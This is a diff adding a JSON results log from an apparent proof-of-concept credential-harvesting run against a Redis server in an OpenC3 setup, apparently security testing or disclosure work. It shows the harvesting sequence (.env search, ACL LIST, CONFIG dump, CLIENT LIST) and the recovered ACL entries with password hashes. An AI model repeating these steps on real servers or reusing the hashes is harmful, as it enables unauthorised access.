@@ -1,0 +1,152 @@
+{
+  "poc_id": "POC-05",
+  "poc_name": "Credential Harvesting",
+  "mitre_attack": "T1552.001",
+  "timestamp": "2026-04-07T18:04:50.443542",
+  "steps": [
+    {
+      "step": "2a",
+      "action": "ACL LIST",
+      "result": "SUCCESS",
+      "entries": 6
+    },
+    {
+      "step": "2b",
+      "action": "Redis CONFIG dump",
+      "result": "SUCCESS",
+      "sensitive_keys": [
+        "masterauth",
+        "primaryauth",
+        "requirepass",
+        "tls-auth-clients",
+        "tls-auth-clients-user",
+        "tls-client-key-file-pass",
+        "tls-key-file-pass"
+      ]
+    },
+    {
+      "step": "2c",
+      "action": "CLIENT LIST",
+      "result": "SUCCESS",
+      "clients": 38
+    },
+    {
+      "step": 2,
+      "result": "FAIL",
+      "error": "User admin has no permissions to run the 'scan' command"
+    }
+  ],
+  "credentials_found": [
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin"
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user hacker on sanitize-payload #a109e36947ad56de1dca1cc49f0ef8ac9ad9a7b1aa0df41fb3c4cb73c1ff01ea ~* resetchannels +@all"
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info"
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection"
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "masterauth",
+      "value": ""
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "primaryauth",
+      "value": ""
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "requirepass",
+      "value": ""
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "tls-auth-clients",
+      "value": "yes"
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "tls-auth-clients-user",
+      "value": "off"
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "tls-client-key-file-pass",
+      "value": ""
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "tls-key-file-pass",
+      "value": ""
+    }
+  ],
+  "success": false,
+  "log": [
+    "[2026-04-07 18:04:50.443] ============================================================",
+    "[2026-04-07 18:04:50.443] POC-05: 憑證收集 / Credential Harvesting",
+    "[2026-04-07 18:04:50.443] ============================================================",
+    "[2026-04-07 18:04:50.443] \n[STEP 1] 搜尋 .env 檔案 / Searching for .env files...",
+    "[2026-04-07 18:04:50.443] [INFO] No .env credentials found via file paths",
+    "[2026-04-07 18:04:50.443] \n[STEP 2] 從 Redis 收集憑證 / Harvesting from Redis...",
+    "[2026-04-07 18:04:50.445] [INFO] PING denied, trying ACL WHOAMI fallback...",
+    "[2026-04-07 18:04:50.445] [SUCCESS] Connected to Redis as 'admin'",
+    "[2026-04-07 18:04:50.445] \n[STEP 2a] ACL 資訊 / ACL info...",
+    "[2026-04-07 18:04:50.445] [SUCCESS] ACL LIST (6 entries):",
+    "[2026-04-07 18:04:50.445]   user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin",
+    "[2026-04-07 18:04:50.445]   user default off sanitize-payload resetchannels -@all",
+    "[2026-04-07 18:04:50.445]   user hacker on sanitize-payload #a109e36947ad56de1dca1cc49f0ef8ac9ad9a7b1aa0df41fb3c4cb73c1ff01ea ~* resetchannels +@all",
+    "[2026-04-07 18:04:50.445]   user healthcheck on nopass sanitize-payload resetchannels -@all +cluster|info +ping",
+    "[2026-04-07 18:04:50.445]   user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info",
+    "[2026-04-07 18:04:50.445]   user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection",
+    "[2026-04-07 18:04:50.445] \n[STEP 2b] Redis CONFIG 敏感設定 / Sensitive config...",
+    "[2026-04-07 18:04:50.446] [CREDENTIAL] Redis CONFIG: masterauth = ",
+    "[2026-04-07 18:04:50.446] [CREDENTIAL] Redis CONFIG: primaryauth = ",
+    "[2026-04-07 18:04:50.446] [CREDENTIAL] Redis CONFIG: requirepass = ",
+    "[2026-04-07 18:04:50.446] [CREDENTIAL] Redis CONFIG: tls-auth-clients = yes",
+    "[2026-04-07 18:04:50.446] [CREDENTIAL] Redis CONFIG: tls-auth-clients-user = off",
+    "[2026-04-07 18:04:50.446] [CREDENTIAL] Redis CONFIG: tls-client-key-file-pass = ",
+    "[2026-04-07 18:04:50.446] [CREDENTIAL] Redis CONFIG: tls-key-file-pass = ",
+    "[2026-04-07 18:04:50.446] \n[STEP 2c] Redis 連線清單 / Client list...",
+    "[2026-04-07 18:04:50.446] [SUCCESS] 38 connected clients:",
+    "[2026-04-07 18:04:50.446]   addr=172.18.0.6:50520 name= user=openc3 cmd=hset",
+    "[2026-04-07 18:04:50.446]   addr=172.18.0.6:50526 name= user=openc3 cmd=hget",
+    "[2026-04-07 18:04:50.446]   addr=172.18.0.6:50540 name= user=openc3 cmd=hset",
+    "[2026-04-07 18:04:50.446]   addr=172.18.0.9:59952 name= user=openc3 cmd=hgetall",
+    "[2026-04-07 18:04:50.446]   addr=172.18.0.9:59954 name= user=openc3 cmd=hgetall",
+    "[2026-04-07 18:04:50.446]   addr=172.18.0.6:34720 name= user=openc3 cmd=hset",
+    "[2026-04-07 18:04:50.446]   addr=172.18.0.8:32844 name= user=openc3 cmd=hgetall",
+    "[2026-04-07 18:04:50.446]   addr=172.18.0.8:49186 name= user=openc3 cmd=hset",
+    "[2026-04-07 18:04:50.446]   addr=172.18.0.8:49198 name= user=openc3 cmd=hgetall",
+    "[2026-04-07 18:04:50.446]   addr=172.18.0.8:49180 name= user=openc3 cmd=ping",
+    "[2026-04-07 18:04:50.446] \n[STEP 2d] 搜尋 Redis keys 中的憑證 / Searching keys...",
+    "[2026-04-07 18:04:50.446] [FAIL] Redis connection: User admin has no permissions to run the 'scan' command",
+    "[2026-04-07 18:04:50.446] \n============================================================",
+    "[2026-04-07 18:04:50.446] [RESULT] 共發現 11 個憑證",
+    "[2026-04-07 18:04:50.446] [RESULT] 11 credentials found",
+    "[2026-04-07 18:04:50.446]   [Redis ACL] acl_entry = user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin",
+    "[2026-04-07 18:04:50.446]   [Redis ACL] acl_entry = user hacker on sanitize-payload #a109e36947ad56de1dca1cc49f0ef8ac9ad9a7b1aa0df41fb3c4cb73c1ff01ea ~* resetchannels +@all",
+    "[2026-04-07 18:04:50.446]   [Redis ACL] acl_entry = user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info",
+    "[2026-04-07 18:04:50.446]   [Redis ACL] acl_entry = user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection",
+    "[2026-04-07 18:04:50.446]   [Redis CONFIG] masterauth = ",
+    "[2026-04-07 18:04:50.446]   [Redis CONFIG] primaryauth = ",
+    "[2026-04-07 18:04:50.446]   [Redis CONFIG] requirepass = ",
+    "[2026-04-07 18:04:50.446]   [Redis CONFIG] tls-auth-clients = yes",
+    "[2026-04-07 18:04:50.446]   [Redis CONFIG] tls-auth-clients-user = off",
+    "[2026-04-07 18:04:50.446]   [Redis CONFIG] tls-client-key-file-pass = ",
+    "[2026-04-07 18:04:50.446]   [Redis CONFIG] tls-key-file-pass = ",
+    "[2026-04-07 18:04:50.446] ============================================================"
+  ]
+}
